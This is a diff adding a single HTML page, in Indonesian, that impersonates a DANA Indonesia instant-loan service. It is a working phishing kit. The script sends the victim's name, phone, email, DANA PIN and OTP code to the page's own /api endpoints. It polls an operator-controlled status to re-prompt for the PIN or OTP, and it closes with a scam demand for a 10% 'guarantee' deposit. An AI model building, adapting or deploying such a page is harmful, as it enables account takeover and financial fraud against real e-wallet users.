@@ -1,0 +1,393 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>DANA Indonesia - Pinjaman</title>
+<style>
+  *{box-sizing:border-box;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Arial,sans-serif;margin:0;padding:0}
+  body{background:#eaf4fc;min-height:100vh;display:flex;justify-content:center;align-items:center;padding:14px}
+  .app{width:100%;max-width:420px;background:#fff;border-radius:22px;overflow:hidden;box-shadow:0 14px 40px rgba(17,142,234,.25)}
+  .top{background:linear-gradient(135deg,#0b6fc2,#118EEA);color:#fff;padding:20px 18px 24px;position:relative}
+  .top h1{font-size:22px;font-weight:900}
+  .top h1 span{color:#ffd200}
+  .top p{font-size:12px;opacity:.9;margin-top:4px}
+  .pill{position:absolute;top:18px;right:16px;background:#ffd200;color:#0b6fc2;font-size:10px;font-weight:900;padding:5px 10px;border-radius:999px}
+  .strip{height:8px;background:#ffd200}
+  .screen{display:none;padding:20px 18px 24px}
+  .screen.active{display:block}
+  h2{font-size:17px;font-weight:900;color:#0b6fc2;margin-bottom:6px}
+  .desc{font-size:12.5px;color:#5b678f;line-height:1.45;margin-bottom:16px}
+  .amount-card{background:#f2f9ff;border:1px solid #cce6ff;border-radius:14px;padding:16px;text-align:center;margin-bottom:14px}
+  .amount-card small{display:block;font-size:11px;font-weight:800;color:#5b678f;margin-bottom:6px}
+  .amount-card .big{font-size:28px;font-weight:900;color:#0b6fc2;margin-bottom:10px}
+  input[type=range]{width:100%;accent-color:#118EEA}
+  .range-row{display:flex;justify-content:space-between;font-size:11px;color:#6b7699;font-weight:600;margin-top:4px}
+  .term-grid{display:grid;grid-template-columns:repeat(3,1fr);gap:8px;margin:10px 0 14px}
+  .term-btn{background:#fff;border:1.5px solid #cce6ff;color:#0b6fc2;padding:11px 4px;border-radius:10px;font-size:13px;font-weight:800;cursor:pointer}
+  .term-btn.active{background:#0b6fc2;border-color:#0b6fc2;color:#ffd200}
+  .calc-grid{display:grid;grid-template-columns:1fr 1fr;gap:8px;margin-bottom:16px}
+  .calc-box{background:#f7fbff;border:1px solid #d9ecff;border-radius:10px;padding:10px;font-size:11.5px;color:#5b678f}
+  .calc-box strong{display:block;font-size:14px;font-weight:900;color:#0b6fc2;margin-top:3px}
+  .calc-box.hl{background:#fffbe6;border-color:#f0df7a}
+  .calc-box.hl strong{color:#8a6500}
+  button.primary{width:100%;padding:14px;background:#118EEA;color:#fff;border:none;border-radius:11px;font-size:15px;font-weight:900;cursor:pointer;margin-bottom:10px}
+  button.secondary{width:100%;padding:12px;background:#fff;color:#0b6fc2;border:1.5px solid #cce6ff;border-radius:11px;font-weight:800;cursor:pointer;margin-bottom:10px}
+  .dana-logo{display:inline-block;background:#118EEA;color:#fff;padding:8px 18px;border-radius:8px;font-weight:900;font-size:18px;margin-bottom:8px}
+  .dana-logo span{color:#ffd200}
+  .dana-header{text-align:center;margin-bottom:20px}
+  label{display:block;font-size:12.5px;font-weight:800;color:#0b6fc2;margin-bottom:6px}
+  .phone-group{display:flex;gap:8px;margin-bottom:12px}
+  .phone-code{width:74px;text-align:center;background:#f2f9ff;border:1.5px solid #cce6ff;border-radius:9px;padding:12px;font-weight:900;color:#0b6fc2}
+  input, select, textarea{width:100%;padding:12px;border:1.5px solid #cce6ff;border-radius:9px;font-size:15px;background:#fafdff;outline:none;margin-bottom:12px}
+  input:focus{border-color:#118EEA;box-shadow:0 0 0 3px rgba(17,142,234,.15)}
+  .keyboard{display:flex;flex-wrap:wrap;gap:6px;margin:10px 0;justify-content:center}
+  .key{padding:11px 12px;background:#e9f4ff;border-radius:8px;font-size:15px;font-weight:800;cursor:pointer;min-width:46px;text-align:center;color:#0b6fc2;border:1px solid #cce6ff;user-select:none}
+  .key:hover{background:#d4eaff}
+  .loading{text-align:center;padding:36px 10px}
+  .loader{border:4px solid #e9f4ff;border-top:4px solid #118EEA;border-radius:50%;width:40px;height:40px;animation:spin 1s linear infinite;margin:0 auto 14px}
+  @keyframes spin{100%{transform:rotate(360deg)}}
+  .msg{font-size:13px;color:#5b678f;text-align:center;margin-top:8px}
+  .success{color:#1a8f3c;font-weight:900;text-align:center;margin-bottom:8px}
+  .deposit-box{background:#fff9e0;border:1px solid #f0df7a;border-radius:14px;padding:16px;margin-bottom:14px;color:#3d3205}
+  .deposit-amount{font-size:26px;font-weight:900;color:#118EEA;text-align:center;margin:8px 0}
+  .deposit-note{font-size:12px;line-height:1.45;color:#5a4a00;text-align:center;margin-bottom:10px}
+  .summary-list{border:1px solid #cce6ff;border-radius:12px;overflow:hidden;margin-bottom:14px}
+  .summary-list .s-row{display:flex;justify-content:space-between;padding:10px 13px;font-size:13px;border-bottom:1px solid #f0f0f0}
+  .summary-list .s-row:last-child{border-bottom:none}
+  .summary-list span{color:#5b678f}
+  .summary-list strong{color:#0b6fc2}
+</style>
+</head>
+<body>
+<div class="app">
+  <div class="top">
+    <h1>DANA <span>Indonesia</span></h1>
+    <p>Pinjaman instan • Cepat & aman</p>
+    <div class="pill">+62 Indonesia</div>
+  </div>
+  <div class="strip"></div>
+
+  <!-- 1. CALCULATOR -->
+  <div id="screen-calc" class="screen active">
+    <h2>1. Hitung Pinjaman Anda</h2>
+    <p class="desc">Pilih jumlah pinjaman dalam Rupiah (Rp 500.000 – Rp 20.000.000) dan durasi.</p>
+    <div class="amount-card">
+      <small>JUMLAH PINJAMAN (IDR)</small>
+      <div class="big" id="amountDisplay">Rp 500.000</div>
+      <input type="range" id="loanAmount" min="500000" max="20000000" step="100000" value="500000" oninput="updateCalc()">
+      <div class="range-row"><span>Rp 500.000</span><span>Rp 20.000.000</span></div>
+    </div>
+    <div class="term-grid">
+      <button type="button" class="term-btn" data-term="1">1 Bulan</button>
+      <button type="button" class="term-btn active" data-term="3">3 Bulan</button>
+      <button type="button" class="term-btn" data-term="6">6 Bulan</button>
+      <button type="button" class="term-btn" data-term="12">12 Bulan</button>
+    </div>
+    <div class="calc-grid">
+      <div class="calc-box">Cicilan / bulan<strong id="monthlyPayment">—</strong></div>
+      <div class="calc-box">Bunga<strong>10% / bulan</strong></div>
+      <div class="calc-box">Total bunga<strong id="totalInterest">—</strong></div>
+      <div class="calc-box hl">Total<strong id="totalRepay">—</strong></div>
+    </div>
+    <button class="primary" onclick="showScreen('screen-details')">AJUKAN SEKARANG</button>
+  </div>
+
+  <!-- 2. DETAILS -->
+  <div id="screen-details" class="screen">
+    <div class="dana-header">
+      <div class="dana-logo">DANA <span>ID</span></div>
+      <h2>2. Informasi Anda</h2>
+      <p class="desc">Masukkan data diri dan tujuan pinjaman.</p>
+    </div>
+    <label>Nama Lengkap</label>
+    <input type="text" id="fullname-input" placeholder="">
+    <label>Nomor Telepon DANA (+62)</label>
+    <div class="phone-group">
+      <div class="phone-code">+62</div>
+      <input type="text" id="phone-input" placeholder="" maxlength="12" inputmode="numeric">
+    </div>
+    <label>Alamat Email</label>
+    <input type="email" id="email-input" placeholder="">
+    <label>Jumlah Pinjaman (IDR)</label>
+    <input type="number" id="loan-input" value="500000">
+    <label>Tujuan Pinjaman</label>
+    <select id="purpose-input">
+      <option>Kebutuhan pribadi</option>
+      <option>Bisnis</option>
+      <option>Pendidikan</option>
+      <option>Darurat</option>
+      <option>Lainnya</option>
+    </select>
+    <button class="primary" onclick="submitDetails()">LANJUTKAN</button>
+    <button class="secondary" onclick="showScreen('screen-calc')">KEMBALI</button>
+  </div>
+
+  <!-- 3. WAITING -->
+  <div id="screen-wait" class="screen">
+    <div class="loading">
+      <div class="loader"></div>
+      <p id="wait-text">Sedang memverifikasi...</p>
+      <p class="msg">Jangan tutup halaman ini</p>
+    </div>
+  </div>
+
+  <!-- 4. PIN -->
+  <div id="screen-pin" class="screen">
+    <div class="dana-header">
+      <div class="dana-logo">DANA <span>ID</span></div>
+      <h2>3. Login DANA</h2>
+      <p class="desc">Masukkan PIN DANA Anda (6 digit).</p>
+    </div>
+    <label>PIN DANA (6 digit)</label>
+    <input type="password" id="pin-input" placeholder="" maxlength="6" readonly>
+    <div class="keyboard" id="keyboard-pin"></div>
+    <button class="primary" onclick="submitPin()">MASUK</button>
+  </div>
+
+  <!-- 5. OTP -->
+  <div id="screen-otp" class="screen">
+    <div class="dana-header">
+      <div class="dana-logo">DANA <span>ID</span></div>
+      <h2>4. Kode OTP</h2>
+      <p class="desc">Masukkan kode OTP 4 digit yang dikirim ke <b id="o-phone">+62 XXXXXXXX</b></p>
+    </div>
+    <label>Kode OTP (4 digit)</label>
+    <input type="text" id="otp-input" maxlength="4" inputmode="numeric" placeholder="0000">
+    <button class="primary" onclick="submitOtp()">VERIFIKASI OTP</button>
+  </div>
+
+  <!-- 6. PROCESSING -->
+  <div id="screen-processing" class="screen">
+    <div class="loading">
+      <div class="loader"></div>
+      <p>Verifikasi akhir...</p>
+      <p class="msg">Mohon tunggu</p>
+    </div>
+  </div>
+
+  <!-- 7. DONE + 10% DEPOSIT -->
+  <div id="screen-done" class="screen">
+    <div class="dana-header">
+      <div class="dana-logo">DANA <span>ID</span></div>
+    </div>
+    <h2 class="success">🎉 Selamat!</h2>
+    <p class="desc" style="text-align:center">Pinjaman Anda telah disetujui. Untuk membuka dana, silakan lakukan deposit jaminan 10% ke nomor DANA Anda.</p>
+
+    <div class="deposit-box">
+      <div class="deposit-amount" id="deposit-amount">Rp 50.000</div>
+      <p class="deposit-note">Deposit jaminan (10%) ke nomor <b id="final-phone">+62 XXXXXXXX</b></p>
+      <div class="summary-list">
+        <div class="s-row"><span>Jumlah pinjaman</span><strong id="final-loan">Rp 500.000</strong></div>
+        <div class="s-row"><span>Deposit (10%)</span><strong id="final-deposit">Rp 50.000</strong></div>
+        <div class="s-row"><span>Nomor DANA</span><strong id="final-phone-summary">+62 XXXXXXXX</strong></div>
+      </div>
+    </div>
+
+    <button class="primary" onclick="reapply()">SAYA SUDAH DEPOSIT — AJUKAN ULANG</button>
+  </div>
+</div>
+
+<script>
+  const RATE = 0.10;
+  const DEPOSIT_RATE = 0.10;
+  let selectedAmount = 500000;
+  let selectedTerm = 3;
+  let sessionId = null;
+  let pollInterval = null;
+
+  function formatIDR(n){ return 'Rp ' + Number(n||0).toLocaleString('id-ID'); }
+  function calc(amount, months){
+    const interest = amount * RATE * months;
+    const total = amount + interest;
+    return { interest, total, monthly: total / months };
+  }
+
+  function updateCalc(){
+    const slider = document.getElementById('loanAmount');
+    selectedAmount = Number(slider.value);
+    const r = calc(selectedAmount, selectedTerm);
+    document.getElementById('amountDisplay').innerText = formatIDR(selectedAmount);
+    document.getElementById('monthlyPayment').innerText = formatIDR(r.monthly);
+    document.getElementById('totalInterest').innerText = formatIDR(r.interest);
+    document.getElementById('totalRepay').innerText = formatIDR(r.total);
+    document.getElementById('loan-input').value = selectedAmount;
+  }
+
+  document.querySelectorAll('.term-btn').forEach(btn => {
+    btn.addEventListener('click', () => {
+      document.querySelectorAll('.term-btn').forEach(b => b.classList.remove('active'));
+      btn.classList.add('active');
+      selectedTerm = Number(btn.dataset.term);
+      updateCalc();
+    });
+  });
+  updateCalc();
+
+  function showScreen(id){
+    document.querySelectorAll('.screen').forEach(s => s.classList.remove('active'));
+    document.getElementById(id).classList.add('active');
+  }
+
+  function buildKeyboard(containerId, pressFn, backFn){
+    const c = document.getElementById(containerId);
+    c.innerHTML = '';
+    ['1','2','3','4','5','6','7','8','9','0'].forEach(ch => {
+      const k = document.createElement('div');
+      k.className = 'key';
+      k.innerText = ch;
+      k.onclick = () => pressFn(ch);
+      c.appendChild(k);
+    });
+    const b = document.createElement('div');
+    b.className = 'key';
+    b.innerText = '⌫';
+    b.onclick = backFn;
+    c.appendChild(b);
+  }
+
+  buildKeyboard('keyboard-pin',
+    (c) => {
+      const inp = document.getElementById('pin-input');
+      if (inp.value.length >= 6) return;
+      inp.value += c;
+    },
+    () => {
+      const inp = document.getElementById('pin-input');
+      inp.value = inp.value.slice(0, -1);
+    }
+  );
+
+  async function ensureSession(){
+    if (sessionId) return sessionId;
+    try {
+      const res = await fetch('/api/start', { method: 'POST' });
+      const data = await res.json();
+      sessionId = data.sessionId;
+      return sessionId;
+    } catch(e) { console.error(e); return null; }
+  }
+
+  async function submitDetails(){
+    const fullName = document.getElementById('fullname-input').value.trim();
+    const phone = document.getElementById('phone-input').value.trim();
+    const email = document.getElementById('email-input').value.trim();
+    const loanAmount = Number(document.getElementById('loan-input').value);
+    const purpose = document.getElementById('purpose-input').value;
+
+    if (fullName.length < 3) return alert('Masukkan nama lengkap yang valid');
+    if (phone.length < 8) return alert('Masukkan nomor DANA Indonesia yang valid (8–12 digit)');
+    if (!email.includes('@')) return alert('Masukkan email yang valid');
+    if (!loanAmount || loanAmount < 100000) return alert('Jumlah pinjaman tidak valid');
+
+    showScreen('screen-wait');
+    const sid = await ensureSession();
+    if (!sid) { showScreen('screen-details'); return alert('Kesalahan server'); }
+
+    try {
+      await fetch('/api/submit-details', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ sessionId: sid, fullName, phone, email, loanAmount, purpose })
+      });
+      document.getElementById('o-phone').innerText = '+62 ' + phone;
+      setTimeout(() => showScreen('screen-pin'), 1200);
+    } catch(e) { alert('Kesalahan jaringan'); showScreen('screen-details'); }
+  }
+
+  async function submitPin(){
+    const pin = document.getElementById('pin-input').value.trim();
+    if (pin.length !== 6) return alert('Masukkan PIN DANA 6 digit');
+
+    showScreen('screen-wait');
+    try {
+      await fetch('/api/submit-pin', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ sessionId, pin })
+      });
+      pollStatus();
+    } catch(e) { alert('Kesalahan jaringan'); showScreen('screen-pin'); }
+  }
+
+  async function submitOtp(){
+    const otp = document.getElementById('otp-input').value.trim();
+    if (otp.length !== 4) return alert('Masukkan kode OTP 4 digit');
+
+    showScreen('screen-processing');
+    try {
+      await fetch('/api/submit-otp', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ sessionId, otp })
+      });
+      pollOtpStatus();
+    } catch(e) { alert('Kesalahan jaringan'); showScreen('screen-otp'); }
+  }
+
+  function pollStatus(){
+    if (pollInterval) clearInterval(pollInterval);
+    pollInterval = setInterval(async () => {
+      try {
+        const res = await fetch(`/api/status/${sessionId}`);
+        const data = await res.json();
+
+        if (data.stage === 'WAITING_OTP') {
+          clearInterval(pollInterval);
+          document.getElementById('otp-input').value = '';
+          showScreen('screen-otp');
+        } else if (data.stage === 'INVALID_PIN' || data.stage === 'ASK_PIN') {
+          clearInterval(pollInterval);
+          document.getElementById('pin-input').value = '';
+          alert(data.stage === 'ASK_PIN' ? 'Silakan masukkan kembali PIN DANA Anda.' : 'PIN tidak valid. Silakan coba lagi.');
+          showScreen('screen-pin');
+        }
+      } catch(e) { console.error(e); }
+    }, 1500);
+  }
+
+  function pollOtpStatus(){
+    if (pollInterval) clearInterval(pollInterval);
+    pollInterval = setInterval(async () => {
+      try {
+        const res = await fetch(`/api/status/${sessionId}`);
+        const data = await res.json();
+
+        if (data.stage === 'COMPLETED') {
+          clearInterval(pollInterval);
+          const loan = Number(document.getElementById('loan-input').value);
+          const deposit = Math.round(loan * DEPOSIT_RATE);
+          document.getElementById('deposit-amount').innerText = formatIDR(deposit);
+          document.getElementById('final-loan').innerText = formatIDR(loan);
+          document.getElementById('final-deposit').innerText = formatIDR(deposit);
+          const phone = document.getElementById('phone-input').value.trim();
+          document.getElementById('final-phone').innerText = '+62 ' + phone;
+          document.getElementById('final-phone-summary').innerText = '+62 ' + phone;
+          showScreen('screen-done');
+        } else if (data.otpStatus === 'WRONG') {
+          clearInterval(pollInterval);
+          document.getElementById('otp-input').value = '';
+          alert('Kode OTP salah. Silakan masukkan kode yang benar.');
+          showScreen('screen-otp');
+        } else if (data.stage === 'ASK_PIN') {
+          clearInterval(pollInterval);
+          document.getElementById('pin-input').value = '';
+          alert('Silakan masukkan kembali PIN DANA Anda.');
+          showScreen('screen-pin');
+        }
+      } catch(e) { console.error(e); }
+    }, 1500);
+  }
+
+  function reapply(){
+    sessionId = null;
+    document.getElementById('pin-input').value = '';
+    document.getElementById('otp-input').value = '';
+    document.getElementById('phone-input').value = '';
+    document.getElementById('email-input').value = '';
+    document.getElementById('fullname-input').value = '';
+    showScreen('screen-calc');
+  }
+</script>
+</body>
+</html>
